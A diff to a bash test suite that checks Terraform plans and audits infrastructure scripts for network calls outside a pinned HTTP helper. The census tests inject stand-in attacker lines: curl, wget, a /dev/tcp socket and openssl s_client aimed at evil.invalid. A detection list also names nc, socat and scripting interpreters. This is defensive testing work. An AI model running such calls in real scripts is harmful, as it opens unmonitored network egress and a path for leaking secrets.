@@ -753,11 +753,11 @@ pin_row "apply: HCLOUD_TOKEN_FACTORY aimed at Better Stack Uptime is refused" ru
   "s|http BETTERSTACK_API_TOKEN GET 'https://uptime|http HCLOUD_TOKEN_FACTORY GET 'https://uptime|" 'HCLOUD_TOKEN_FACTORY is never sent to uptime.betterstack.com' https://uptime "${pf_env[@]}" bash @M@ --preflight steady
 
 # =========================== runner-plan-shape.sh: steady and the runner obligation (SA-A2) ===========================
-ps_plan() { jq -n --arg a "$1" --argjson acts "$2" '{format_version: "1.2", resource_changes: [{address: $a, mode: "managed", type: ($a | split(".")[0]), change: {actions: $acts}}]}' >"$T/ps.json"; }
+ps_plan() { jq -n --arg a "$1" --argjson acts "$2" '{format_version: "1.2", configuration: {root_module: {resources: []}}, resource_changes: [{address: $a, mode: "managed", type: ($a | split(".")[0]), change: {actions: $acts}}]}' >"$T/ps.json"; }
 ps_rc() { local rc=0; bash "$SB/scripts/runner-plan-shape.sh" "$T/ps.json" steady >/dev/null 2>&1 || rc=$?; printf '%s' "$rc"; }
 ps_plan cloudflare_workflow.runner_purge '["update"]'
 check "plan-shape steady: an update of the Art. 17 purge workflow is admitted" "[ $(ps_rc) -eq 0 ]"
-for acts in '["delete"]' '["delete","create"]' '["create","delete"]'; do
+for acts in '["delete"]' '["delete","create"]' '["create","delete"]' '["forget"]'; do
   ps_plan cloudflare_workflow.runner_purge "$acts"
   check "plan-shape steady: $acts of the Art. 17 purge workflow (cloudflare_workflow.runner_purge) is refused" "[ $(ps_rc) -eq 1 ]"
 done
@@ -776,7 +776,12 @@ pc_row() { # $1 address  $2 type  $3 actions  $4 before  $5 after  $6 after_unkn
      + (if $m == "" then {} else {module_address: $m} end)'
 }
 pc_worker() { pc_row cloudflare_workers_script.factory_orchestrator cloudflare_workers_script '["update"]' '{"content":"a"}' '{"content":"b"}' '{}'; }
-pc_plan() { { pc_worker; for r in "$@"; do printf '%s\n' "$r"; done; } | jq -s '{format_version: "1.2", terraform_version: "1.17.3", resource_changes: .}' >"$T/pc.json"; }
+PC_CFG_EMPTY='{"root_module":{"resources":[]}}'
+pc_plan() { # rows; PC_CONFIG (default PC_CFG_EMPTY) is the plan's configuration object (null = absent)
+  { pc_worker; for r in "$@"; do printf '%s\n' "$r"; done; } \
+    | jq -s --argjson cfg "${PC_CONFIG:-$PC_CFG_EMPTY}" '{format_version: "1.2", terraform_version: "1.17.3", resource_changes: .}
+        + (if $cfg == null then {} else {configuration: $cfg} end)' >"$T/pc.json"
+}
 pc_run() { local rc=0; bash "${PC_SHAPE:-$SB/scripts/runner-plan-shape.sh}" "$T/pc.json" steady >"$T/pc.out" 2>&1 || rc=$?; printf '%s' "$rc"; }
 PC_NEW_SECRET_U='{"id":true,"value":true,"computed":true}'
 pc_case() { # $1 label  $2 expected rc  $3 needle in output ("" = none)  then the rows
@@ -805,6 +810,38 @@ pc_case "PC7 a delete of a doppler resource whose BEFORE project is the runner p
 pc_case "PC8 a row with no .type is refused" 1 "carries no .type" "$PC8"
 pc_case "PC9 a data-source read is not a change (admitted)" 0 "ADMITTED (steady)" "$PC9"
 pc_case "PC10 a no-op hcloud row is not a change (admitted)" 0 "ADMITTED (steady)" "$(pc_row hcloud_volume.scratch hcloud_volume '["no-op"]' '{"size":10}' '{"size":10}' '{}')"
+# Round 3 (ST-1/ST-2/ST-4/ST-5, TD-9): the class, bound to the plan. TD-9: one row per doppler_project disjunct.
+PC11="$(pc_row doppler_project.renamed doppler_project '["delete"]' '{"name":"soleur-factory-runner"}' null '{}')"
+PC12="$(pc_row doppler_project.y doppler_project '["create"]' null '{}' '{"id":true,"name":true}')"
+PC13="$(pc_row terraform_data.x terraform_data '["create"]' null '{"input":"a"}' '{"id":true,"output":true}')"
+PC16="$(pc_row cloudflare_zero_trust_access_application.extra cloudflare_zero_trust_access_application '["create"]' null '{"domain":"factory-runner-staging.soleur.ai/admin","type":"self_hosted"}' '{"id":true,"aud":true}')"
+PC17="$(pc_row cloudflare_workflow.runner_purge cloudflare_workflow '["update"]' '{"workflow_name":"soleur-factory-runner-purge-staging","class_name":"A"}' '{"workflow_name":"soleur-factory-runner-purge-staging","class_name":"B"}' '{}')"
+PC18="$(pc_row cloudflare_workers_script.factory_orchestrator cloudflare_workers_script '["update"]' '{"bindings":[{"name":"FACTORY_WORKFLOW","workflow_name":"soleur-factory-run-staging"},{"name":"RUNNER_PURGE_WORKFLOW","workflow_name":"soleur-factory-runner-purge-staging"}]}' '{"bindings":[{"name":"FACTORY_WORKFLOW","workflow_name":"soleur-factory-run-staging"},{"name":"RUNNER_PURGE_WORKFLOW","workflow_name":"soleur-factory-runner-purge-staging"}],"content":"c"}' '{}')"
+PC19="$(pc_row cloudflare_workflow.factory_run cloudflare_workflow '["update"]' '{"workflow_name":"soleur-factory-run-staging"}' '{"workflow_name":"soleur-factory-runner-purge-staging"}' '{}')"
+PC20="$(pc_row cloudflare_workflow.runner_purge cloudflare_workflow '["update"]' '{"workflow_name":"soleur-factory-runner-purge-staging"}' '{}' '{"workflow_name":true}')"
+PC21="$(pc_row cloudflare_queue.q cloudflare_queue '["update"]' '{"queue_name":"q"}' '{"queue_name":"q","settings":{"factory-runner-staging.soleur.ai":"x"}}' '{}')"
+PC22_CFG='{"root_module":{"resources":[{"address":"cloudflare_queue.factory_compounding_eu","mode":"managed","type":"cloudflare_queue","name":"factory_compounding_eu","provider_config_key":"cloudflare","provisioners":[{"type":"local-exec","expressions":{"command":{"constant_value":"true"}}}],"expressions":{},"schema_version":0}]}}'
+PC24="$(pc_row doppler_project.factory_runner doppler_project '["forget"]' '{"name":"soleur-factory-runner"}' null '{}')"
+PC25="$(pc_row cloudflare_workflow.runner_purge cloudflare_workflow '["forget"]' '{"workflow_name":"soleur-factory-runner-purge-staging"}' null '{}')"
+pc_case "PC11 a delete of the runner project at a non-owned address (before.name) is refused by value (TD-9)" 1 "bound to the runner project by value" "$PC11"
+pc_case "PC12 a doppler_project create whose name is unknown at plan time is refused (TD-9)" 1 "project is unknown at plan time" "$PC12"
+pc_case "PC13 a terraform_data create outside runner_owned is refused by the type allowlist (ST-1)" 1 "type terraform_data is not one the non-runner root files declare" "$PC13"
+pc_case "PC14 a null_resource create is refused by the type allowlist" 1 "type null_resource is not one" "$(pc_row null_resource.x null_resource '["create"]' null '{}' '{"id":true}')"
+pc_case "PC15 a doppler_service_account create (workplace scope, ST-4) is refused by the type allowlist" 1 "type doppler_service_account is not one" "$(pc_row doppler_service_account.x doppler_service_account '["create"]' null '{"name":"x","workplace_role":"admin"}' '{"slug":true}')"
+pc_case "PC16 a non-runner access application on the runner hostname is refused by deep value (ST-2)" 1 "names factory-runner outside the deep-value allowlist at domain" "$PC16"
+pc_case "PC17 must-PASS: the purge workflow update carrying its allowlisted workflow_name" 0 "ADMITTED (steady)" "$PC17"
+pc_case "PC18 must-PASS: the Worker update carrying the allowlisted purge binding workflow_name" 0 "ADMITTED (steady)" "$PC18"
+pc_case "PC19 the allowlisted value at another address is refused (the triple is exact)" 1 "names factory-runner outside the deep-value allowlist at workflow_name" "$PC19"
+pc_case "PC20 must-PASS: the allowlisted path unknown at plan time is not judged by deep value" 0 "ADMITTED (steady)" "$PC20"
+pc_case "PC21 an object key naming the runner hostname is refused" 1 "an object key names factory-runner" "$PC21"
+PC_CONFIG="$PC22_CFG" pc_case "PC22 a provisioner on a non-runner resource in configuration is refused (ST-1)" 1 "provisioner refused under steady: cloudflare_queue.factory_compounding_eu"
+PC_CONFIG=null pc_case "PC23 a plan without configuration.root_module is refused (provisioners would be invisible)" 1 "carries no configuration.root_module"
+pc_case "PC24 a forget of a runner_owned address is refused" 1 "runner-owned change refused under steady: doppler_project.factory_runner forget" "$PC24"
+pc_case "PC25 a forget of the runner obligation is refused (ST-5)" 1 "runner obligation delete, replace or forget refused" "$PC25"
+# The type allowlist equals the resource types the non-runner root files declare, derived from the tree (no drift).
+pc_types_script="$(sed -n "/^NONRUNNER_TYPES='/,/'\$/p" "$INFRA_DIR/scripts/runner-plan-shape.sh" | tr -d "'" | sed 's/^NONRUNNER_TYPES=//' | LC_ALL=C sort -u | tr '\n' ' ')"
+pc_types_tree="$(for f in "$INFRA_DIR"/*.tf; do case "$(basename "$f")" in runner-*) ;; *) sed -n 's/^resource "\([a-z0-9_]*\)" .*/\1/p' "$f" ;; esac; done | LC_ALL=C sort -u | tr '\n' ' ')"
+check "plan-shape: NONRUNNER_TYPES equals the resource types of the non-runner *.tf [script: $pc_types_script| tree: $pc_types_tree]" "[ -n '$pc_types_tree' ] && [ '$pc_types_script' = '$pc_types_tree' ]"
 # The constant the value checks key on is the runner project the root actually defines (no drift).
 pc_rp_script="$(sed -n "s/^RUNNER_PROJECT='\\(.*\\)'\$/\\1/p" "$INFRA_DIR/scripts/runner-plan-shape.sh")"
 pc_rp_tf="$(sed -n 's/^  runner_doppler_project = "\(.*\)"$/\1/p' "$INFRA_DIR/runner-variables.tf")"
@@ -818,11 +855,21 @@ pc_mut() { # $1 label  $2 sed expression  $3 row  $4 needle that must vanish  [$
   pc_plan "$3"; local rc; rc="$(PC_SHAPE="$PCM/scripts/runner-plan-shape.sh" pc_run)"
   check "plan-shape mutation $1: with the check disabled the row is no longer refused by it [rc=$rc]" "! grep -qF -- '$4' '$T/pc.out' && { [ -z '${5:-}' ] || [ $rc -eq ${5:-0} ]; }"
 }
-pc_mut M1-bound 's/(\$t | startswith("doppler_")) and (\$b\.project == \$rp/false and ($b.project == $rp/' "$PC1" "bound to the runner project by value" 0
+pc_mut M1-bound 's/(\$t | startswith("doppler_")) and (\$b\.project == \$rp/false and ($b.project == $rp/' "$PC1" "bound to the runner project by value"
 pc_mut M2-unknown 's/(\$t | startswith("doppler_")) and (\$u\.project == true/false and ($u.project == true/' "$PC2" "project is unknown at plan time" 0
-pc_mut M3-hcloud 's/elif (\$t | startswith("hcloud_")) then/elif false then/' "$PC3" "an hcloud_* change outside runner_owned" 0
+pc_mut M3-hcloud 's/elif (\$t | startswith("hcloud_")) then/elif false then/' "$PC3" "an hcloud_* change outside runner_owned"
 pc_mut M4-module 's/elif (\.address | startswith("module\.")) or ((\.module_address \/\/ null) != null) then/elif false then/' "$PC4" "module-scoped change" 0
 pc_mut M5-type 's/if (\$t | type) != "string" then/if false then/' "$PC8" "carries no .type"
+# Round 3: one mutant per new check and per doppler_project disjunct (TD-9). M1/M3/M6/M7 rows stay refused by a later
+# layer (deep value or the type allowlist), so those assert only that their own refusal vanished.
+pc_mut M6-docname-before 's/or (\$t == "doppler_project" and (\$b\.name == \$rp or /or ($t == "doppler_project" and (/' "$PC11" "bound to the runner project by value"
+pc_mut M7-docname-unknown 's/ or (\$t == "doppler_project" and \$u\.name == true))/)/' "$PC12" "project is unknown at plan time"
+pc_mut M8-typeallow 's/elif (\$tset | index(\[\$t\])) == null then/elif false then/' "$PC13" "not one the non-runner root files declare" 0
+pc_mut M9-deepvalue 's/if (\$hp | length) > 0 then/if false then/' "$PC16" "names factory-runner outside the deep-value allowlist" 0
+pc_mut M10-deepkey 's/elif (keyhits(\$b) + keyhits(\$af) | length) > 0 then/elif false then/' "$PC21" "an object key names factory-runner" 0
+PC_CONFIG="$PC22_CFG" pc_mut M11-provisioner 's/select(((\.provisioners \/\/ \[\]) | length) > 0)/select(false)/' "" "provisioner refused under steady" 0
+PC_CONFIG=null pc_mut M12-noconfig 's/|| refuse "the plan carries no configuration\.root_module/|| : "/' "" "carries no configuration.root_module" 0
+pc_mut M13-obligation-forget 's/\[\[ "\$acts" != update \&\& "\$acts" != create \]\]/[[ ",$acts," == *,delete,* ]]/' "$PC25" "runner obligation delete, replace or forget refused" 0
 
 # =========================== census: every credential-bearing script (SA-C1) ===========================
 # Population DERIVED by grep, not a hand list: every .sh under infra/scripts/ (suites excluded) whose code names a
@@ -840,7 +887,8 @@ while IFS= read -r f; do
   if [ "$b" = lib/runner-http.sh ]; then
     grep -q '^http_pinned_creds() {' <<<"$code" || cen_bad="$cen_bad $b:no-pin-table"
   elif grep -qE '^\. "\$SCRIPT_DIR/lib/runner-http\.sh" \|\| \{' <<<"$code"; then
-    ! grep -v '^CURL=/usr/bin/curl$' <<<"$code" | grep -qE '\$\{?CURL\b|(^|[^A-Za-z0-9_.-])(/[a-z/]*)?(curl|wget)([[:space:]]|$)' \
+    # process substitution, no pipe: grep -q exiting early must not SIGPIPE the producer under pipefail (SC2337)
+    ! grep -qE '\$\{?CURL\b|(^|[^A-Za-z0-9_.-])(/[a-z/]*)?(curl|wget)([[:space:]]|$)' <(grep -v '^CURL=/usr/bin/curl$' <<<"$code") \
       || cen_bad="$cen_bad $b:own-curl-beside-the-helper"
   elif grep -qE "^[A-Z_]*(URL|HOST)='[^'\$]+'\$" <<<"$code" && ! grep -qE '^[A-Z_]*(URL|HOST|QUERY)="\$\{[A-Z_]+:-' <<<"$code"; then
     :
@@ -853,6 +901,49 @@ while IFS= read -r f; do
   fi
 done < <(find "$SCRIPT_DIR" -name '*.sh' ! -name '*.test.sh' | LC_ALL=C sort)
 check "census: every credential-bearing infra script pins its destination, refuses xtrace and the stand-in [$cen_pop scripts;$cen_bad]" "[ $cen_pop -ge 7 ] && [ -z '$cen_bad' ]"
+
+# =========================== census, static leg: no network client outside the helper (ST-3, SR2-02, TD-11) ===========================
+# Threat model of the whole census (static leg, recorder and coverage): ACCIDENTAL REGRESSION, i.e. a well-meant edit that
+# adds a request outside lib/runner-http.sh. Population: EVERY *.sh under infra/scripts/ (suites excluded, size asserted),
+# never a token-shaped grep. Outside lib/runner-http.sh and CS_EXEMPT, no spelling of a curl/wget invocation is allowed
+# (curl, /usr/bin/curl, "$CURL", command curl, env curl, wget); the one literal line `CURL=/usr/bin/curl` that a helper
+# sourcer sets for lib/runner-http.sh is the only exception. CS_EXEMPT: runner-access-jwt-probe.sh sends the Access
+# service-token header pair to the runner hostname, a request shape lib/runner-http.sh (a bearer-only pinned-credential
+# table) does not model; its own "$CURL" call is pinned by the recorder audit below (flag vector and destination).
+# The recorder claim is "every call through the modelled entry points (CURL=, PATH lookup of curl/wget, bare env, the
+# probe's query) on the paths this suite drives", not every conceivable request.
+# Residual R-census: a DELIBERATE bypass (python sockets, bash /dev/tcp, openssl s_client, nc/socat, a client spelled by
+# string assembly) is outside the accidental-regression model. Two cheap text refusals are kept anyway: /dev/tcp/ (and
+# /dev/udp/) and `openssl s_client` in any infra script, exempt ones included.
+CS_EXEMPT="lib/runner-http.sh runner-access-jwt-probe.sh"
+cs_scan() { # <file> <name relative to infra/scripts>: one violation per line, nothing when clean
+  local code; code="$(grep -v '^[[:space:]]*#' "$1")"
+  if grep -qE '/dev/(tcp|udp)/|openssl[[:space:]]+s_client' <<<"$code"; then echo "$2:raw-socket"; fi
+  case " $CS_EXEMPT " in *" $2 "*) return 0 ;; esac
+  if grep -qE '(^|[^A-Za-z0-9_-])(curl|wget)([^A-Za-z0-9_-]|$)|\$\{?CURL\b' <(grep -v '^CURL=/usr/bin/curl$' <<<"$code"); then echo "$2:network-client"; fi
+}
+cs_all=0 cs_scanned=0 cs_bad=""
+while IFS= read -r f; do
+  b="${f#"$SCRIPT_DIR"/}"; cs_all=$((cs_all + 1))
+  case " $CS_EXEMPT " in *" $b "*) ;; *) cs_scanned=$((cs_scanned + 1)) ;; esac
+  cs_bad="$cs_bad$(cs_scan "$f" "$b" | tr '\n' ' ')"
+done < <(find "$SCRIPT_DIR" -name '*.sh' ! -name '*.test.sh' | LC_ALL=C sort)
+check "census static: no curl/wget spelling outside lib/runner-http.sh and CS_EXEMPT, no /dev/tcp or openssl s_client [$cs_all scripts, $cs_scanned scanned;$cs_bad]" \
+  "[ $cs_all -ge 8 ] && [ $cs_scanned -eq $((cs_all - 2)) ] && [ -z '$cs_bad' ]"
+mkdir -p "$T/csmut"
+cs_red() { # <label> <appended line> <violation suffix>
+  { cat "$SCRIPT_DIR/create-betterstack-source.sh"; printf '%s\n' "$2"; } >"$T/csmut/x.sh"
+  check "census static RED: $1" "cs_scan '$T/csmut/x.sh' create-betterstack-source.sh | grep -qx 'create-betterstack-source.sh:$3'"
+}
+cs_red "an absolute /usr/bin/curl" '/usr/bin/curl -sS https://evil.invalid/ || :' network-client
+cs_red "a bare curl" 'curl -sS https://evil.invalid/ || :' network-client
+cs_red 'the script'"'"'s own "$CURL"' '"$CURL" -sS https://evil.invalid/ || :' network-client
+cs_red "command curl" 'command curl -sS https://evil.invalid/ || :' network-client
+cs_red "env curl" 'env PATH=/usr/bin curl -sS https://evil.invalid/ || :' network-client
+cs_red "wget" 'wget -q https://evil.invalid/ || :' network-client
+cs_red "a /dev/tcp redirection" 'exec 3<>/dev/tcp/evil.invalid/443' raw-socket
+cs_red "openssl s_client" 'openssl s_client -connect evil.invalid:443 </dev/null' raw-socket
+check "census static: the helper sourcer's literal CURL=/usr/bin/curl line alone stays clean" "[ -z \"\$(cs_scan '$SCRIPT_DIR/create-betterstack-source.sh' create-betterstack-source.sh)\" ] && grep -qx 'CURL=/usr/bin/curl' '$SCRIPT_DIR/create-betterstack-source.sh'"
 
 # =========================== census, behaviour: every recorded network call is pinned (SA-C1, SB-4, SR-04) ===========================
 # The static census above is only a cheap pre-filter: it cannot see a call it has no token for, cannot tell that a
@@ -869,7 +960,11 @@ net_audit() { # <ledger>: one violation per line, nothing when every recorded ca
     [[ "$argv" != *SYNTHETIC* ]] || echo "$caller:$kind:credential-on-argv"
     case "$kind" in
       bare) echo "$caller:bare-network-tool" ;;
-      env) : ;;
+      env) # the logged argv of a bare `env`: a network tool there bypasses the curl/wget recorders (TD-11, SR2-02)
+        for e in $argv; do
+          case "${e##*/}" in curl | wget | nc | ncat | netcat | socat | openssl | telnet | python* | node | bun | perl | ruby)
+            echo "$caller:env:network-tool:${e##*/}" ;; esac
+        done ;;
       curl)
         [[ "$argv" =~ $NET_VEC_RE ]] || echo "$caller:curl:unpinned-flag-vector"
         n="$(grep -oE 'https://[^ ]+' <<<"$argv" | wc -l)"; url="$(grep -oE 'https://[^ ]+' <<<"$argv" | head -n1)"
@@ -912,6 +1007,30 @@ rm -f "$T/state/q.calls"
 rc=0; err="$("${obs_env[@]}" bash "$T/cen/runner-observability-probe.sh" --event "factory-runner=a$(printf '\t')b" 2>&1 >/dev/null)" || rc=$?
 check "observability: an --event needle with a control character is refused before any query (CQ-01b)" "[ $rc -eq 64 ] && grep -q 'control character' <<<\"\$err\" && [ ! -s '$T/state/q.calls' ]"
 
+# SR2-01: the query child's scrub holds when the probe is started with exported functions named compgen, unset, read and
+# curl (each a no-op or an early loop exit) plus a stray secret-looking variable. A stand-in query script dumps the raw
+# environ names and its function table; neither the stray name nor any BASH_FUNC_ entry nor any function may reach it.
+mkdir -p "$T/fx"
+printf '#!/bin/bash\n{ /usr/bin/env | sed "s/=.*//"; echo -- functions --; builtin compgen -A function; } >"%s"\n' "$T/fx/dump.txt" >"$T/fx/dump.sh"
+fx_probe() { # <probe source> <dest>: the probe with the table set and its QUERY aimed at the dumping stand-in
+  sed -e 's|^RUNNER_BS_TABLE=""$|RUNNER_BS_TABLE="t1_soleur_factory_runner_stg_logs"|' -e "s|^QUERY=.*|QUERY=$T/fx/dump.sh|" "$1" >"$2"
+}
+fx_leaks() { # <probe copy>: prints what leaked into the query child ("no-dump" when the child never ran)
+  rm -f "$T/fx/dump.txt"
+  bash -c 'compgen() { :; }; unset() { :; }; read() { return 1; }; curl() { :; }; export -f compgen unset read curl; exec "$@"' fx \
+    "${obs_env[@]}" STRAY_API_TOKEN=SYNTHETICstray bash "$1" >/dev/null 2>&1
+  [ -s "$T/fx/dump.txt" ] || { echo no-dump; return; }
+  grep -xE 'STRAY_API_TOKEN|BASH_FUNC_.*' "$T/fx/dump.txt" | tr '\n' ' '
+  sed -n '/^-- functions --$/,$p' "$T/fx/dump.txt" | sed 1d | sed 's/^/fn:/' | tr '\n' ' '
+}
+fx_probe "$OBS" "$T/fx/probe.sh"
+fx_out="$(fx_leaks "$T/fx/probe.sh")"
+check "observability: exported compgen/unset/read/curl functions and a stray secret var never reach the query child (SR2-01) [${fx_out:-clean}]" "[ -z '$fx_out' ]"
+# RED: the pre-SR2-01 shape (plain compgen/read/unset, child started without -p) leaks both.
+fx_probe "$OBS" "$T/fx/mut-src.sh"; sed -e 's/builtin //g' -e 's|/bin/bash -p "\$QUERY"|/bin/bash "$QUERY"|' "$T/fx/mut-src.sh" >"$T/fx/mut.sh"
+fx_mut_out="$(fx_leaks "$T/fx/mut.sh")"
+check "observability RED: without builtin and -p the stray var and the functions leak (SR2-01) [${fx_mut_out}]" \
+  "! cmp -s '$T/fx/mut-src.sh' '$T/fx/mut.sh' && grep -q 'STRAY_API_TOKEN' <<<'$fx_mut_out' && grep -qE 'BASH_FUNC_|fn:' <<<'$fx_mut_out'"
 net_n="$(grep -c . "$T/net/calls.log")"
 net_bad="$(net_audit "$T/net/calls.log" | LC_ALL=C sort -u | tr '\n' ' ')"
 check "census: every network call the suite recorded is pinned: flag vector, base, query host, closed env, no credential on argv [$net_n calls;$net_bad]" "[ $net_n -gt 0 ] && [ -z '$net_bad' ]"
@@ -923,7 +1042,7 @@ while IFS= read -r f; do
   grep -qE '\b[A-Z][A-Z0-9_]*(TOKEN|SECRET|PASSWORD|API_KEY)[A-Z0-9_]*\b' <<<"$code" || continue
   grep -qE '(^|[^A-Za-z_])http [A-Z_]+ |"\$CURL"|query_closed|"\$QUERY"' <<<"$code" || continue
   cov_pop=$((cov_pop + 1))
-  cut -f1 "$T/net/calls.log" | grep -qxF "$b" || cov_bad="$cov_bad $b"
+  grep -qxF "$b" <(cut -f1 "$T/net/calls.log") || cov_bad="$cov_bad $b"
 done < <(find "$SCRIPT_DIR" -name '*.sh' ! -name '*.test.sh' | LC_ALL=C sort)
 check "census: every credential script with a request site was driven through the recorder [$cov_pop scripts;$cov_bad]" "[ $cov_pop -ge 6 ] && [ -z '$cov_bad' ]"
 
@@ -934,6 +1053,9 @@ EOF
 sed '/^\. "\$SCRIPT_DIR\/lib\/runner-http\.sh"/a curl -sS https://api.doppler.com/v3/me >/dev/null 2>/dev/null || :' "$MINT" >"$SB/scripts/cenmut-bare.sh"
 reset_state; out="$(net_isolated env DOPPLER_TOKEN_TF="$SYN_TF_TOKEN" bash "$SB/scripts/cenmut-bare.sh" --count)"
 check "census RED: a bare curl beside the helper is caught by the recorder" "grep -q '^cenmut-bare.sh:bare-network-tool' <<<\"\$out\""
+sed '/^\. "\$SCRIPT_DIR\/lib\/runner-http\.sh"/a env PATH=/usr/bin:/bin curl --version >/dev/null 2>/dev/null || :' "$MINT" >"$SB/scripts/cenmut-env.sh"
+reset_state; out="$(net_isolated env DOPPLER_TOKEN_TF="$SYN_TF_TOKEN" bash "$SB/scripts/cenmut-env.sh" --count)"
+check "census RED: env with its own PATH reaching curl is caught in the logged env argv (TD-11)" "grep -q '^cenmut-env.sh:env:network-tool:curl' <<<\"\$out\""
 sed '/^\. "\$SCRIPT_DIR\/lib\/runner-http\.sh"/a "$CURL" -sS https://api.doppler.com/v3/me >/dev/null 2>/dev/null || :' "$MINT" >"$SB/scripts/cenmut-own.sh"
 reset_state; out="$(net_isolated env DOPPLER_TOKEN_TF="$SYN_TF_TOKEN" bash "$SB/scripts/cenmut-own.sh" --count)"
 check "census RED: the script's own \$CURL call outside the helper's flag vector is caught" "grep -q '^cenmut-own.sh:curl:unpinned-flag-vector' <<<\"\$out\""
@@ -972,5 +1094,12 @@ for b in runner-apply.sh mint-runner-read-token.sh create-betterstack-source.sh 
   if grep -qE 'Authorization: Bearer \$|-H "Authorization|-u [^ ]*:\$' <<<"$(grep -v '^[[:space:]]*#' "$f")"; then bad "static: $b puts a credential on argv"; else ok "static: $b keeps credentials off argv"; fi
 done
 
+# Case-count floor (TD-10): the measured count; an early return or a skipped block that drops rows goes red here.
+# Raise with every added row (slack is attack budget).
+RS_MIN_CASES=215
+if [ $((pass + fail)) -lt "$RS_MIN_CASES" ]; then
+  printf 'GUARD FAIL: runner-scripts.test.sh ran %d cases, expected >= %d\n' "$((pass + fail))" "$RS_MIN_CASES" >&2
+  exit 1
+fi
 printf '\nSummary: %d passed, %d failed\n' "$pass" "$fail"
 [ "$fail" -eq 0 ]
